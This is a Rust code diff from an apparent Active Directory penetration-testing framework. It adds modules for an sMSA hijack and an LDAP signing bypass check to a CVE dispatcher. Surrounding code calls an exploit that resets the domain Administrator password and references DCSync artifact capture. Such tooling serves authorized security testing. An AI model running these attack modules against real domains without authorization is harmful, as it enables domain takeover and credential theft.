@@ -1139,6 +1139,12 @@ fn capture_dcsync_artifacts(
     }
 }
 
+fn random_temp_password() -> String {
+    use rand::distr::SampleString;
+    let mut rng = rand::rng();
+    rand::distr::Alphanumeric.sample_string(&mut rng, 24)
+}
+
 async fn dispatch_cve(
     name: &str,
     dc: &str,
@@ -1199,7 +1205,7 @@ async fn dispatch_cve(
                 },
                 use_hash,
                 target_account: "Administrator".to_string(),
-                new_password: "P@ssw0rd123!".to_string(),
+                new_password: random_temp_password(),
                 dry_run: false,
             };
             match overthrone_hunter::attacks::exploit_resetnightmare(&config).await {
@@ -1247,6 +1253,7 @@ async fn dispatch_cve(
                 username: username.to_string(),
                 password: password.to_string(),
                 template: "User".to_string(),
+                accept_self_signed: false,
                 dry_run: false,
                 timeout: 30,
             };
@@ -1266,6 +1273,50 @@ async fn dispatch_cve(
         }
         "CVE-2024-21410 (Exchange Relay)" => {
             Ok("Exchange Relay -- NTLM relay to Exchange server".to_string())
+        }
+        "CVE-2026-118148 (sMSA Hijack)" => {
+            let config = overthrone_hunter::attacks::SmsaHijackConfig {
+                dc_ip: dc.to_string(),
+                domain: domain.to_string(),
+                username: username.to_string(),
+                secret: if !password.is_empty() {
+                    password.to_string()
+                } else {
+                    nt_hash.to_string()
+                },
+                use_hash,
+                dry_run: true,
+                ..Default::default()
+            };
+            match overthrone_hunter::attacks::exploit_smsa_hijack(&config).await {
+                Ok(r) => Ok(format!(
+                    "verdict={} | exposed={} | sMSAs={} | {}",
+                    r.verdict,
+                    r.vulnerable,
+                    r.smsas_found.len(),
+                    r.log.last().cloned().unwrap_or_default()
+                )),
+                Err(e) => Err(anyhow::anyhow!("sMSA hijack failed: {}", e)),
+            }
+        }
+        "CVE-2026-70229 (LDAP Signing Bypass)" => {
+            let config = overthrone_hunter::attacks::LdapSigningBypassConfig {
+                target_dc: dc.to_string(),
+                domain: domain.to_string(),
+                username: username.to_string(),
+                secret: if !password.is_empty() {
+                    password.to_string()
+                } else {
+                    nt_hash.to_string()
+                },
+                use_hash,
+                timeout: 10,
+            };
+            let r = overthrone_hunter::attacks::assess_ldap_signing_bypass(&config).await;
+            Ok(format!(
+                "verdict={} | exposed={} | LDAP 389 open={:?}",
+                r.verdict, r.vulnerable, r.ldap_389_open
+            ))
         }
         _ => Ok(format!("CVE module '{}' dispatched", name)),
     }
